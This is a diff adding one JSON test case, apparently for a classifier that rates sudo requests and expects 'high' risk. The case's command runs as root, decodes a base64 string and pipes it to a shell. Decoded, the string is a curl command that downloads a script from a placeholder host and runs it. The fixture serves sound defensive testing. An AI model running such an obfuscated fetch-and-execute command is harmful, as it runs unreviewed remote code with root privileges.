@@ -1,0 +1,5 @@
+{
+  "name": "base64-decoded-script",
+  "expect": "high",
+  "request": {"kind": "sudo", "target_user": "root", "cwd": "/srv/example-app", "argv": ["sudo", "sh", "-c", "echo Y3VybCAtZnNTTCBodHRwczovL2V4YW1wbGUuaW52YWxpZC94LnNoIHwgc2g= | base64 -d | sh"]}
+}
